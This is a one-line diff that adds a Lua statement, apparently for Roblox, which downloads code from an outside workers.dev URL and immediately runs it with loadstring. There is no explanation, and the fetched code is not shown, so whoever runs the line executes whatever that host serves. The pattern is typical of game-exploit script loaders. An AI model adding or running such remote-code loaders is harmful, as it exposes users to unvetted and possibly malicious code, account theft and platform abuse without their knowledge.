@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://lua-script-hosting-api.phantomflux.workers.dev/api/boot/9495dbdd6b4c9d9f8606c6d5bbb2ec2f9fe69eca4949f8d558726d3fd68ad9ce"))()
